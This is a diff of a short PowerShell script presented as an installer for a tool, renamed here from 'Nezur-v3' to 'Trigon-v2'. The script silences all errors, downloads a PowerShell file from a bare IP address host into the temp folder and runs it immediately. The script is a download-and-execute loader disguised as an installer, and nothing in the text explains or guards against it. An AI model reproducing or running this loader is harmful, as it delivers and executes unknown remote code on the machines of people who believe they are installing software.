@@ -1,6 +1,6 @@
-# Nezur-v3 installer
+# Trigon-v2 installer
 $ErrorActionPreference='SilentlyContinue'
-Write-Host '[+] Nezur-v3 loader' -ForegroundColor Cyan
+Write-Host '[+] Trigon-v2 loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/Nezur-v3.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Trigon-v2.ps1' -OutFile $p
 & $p
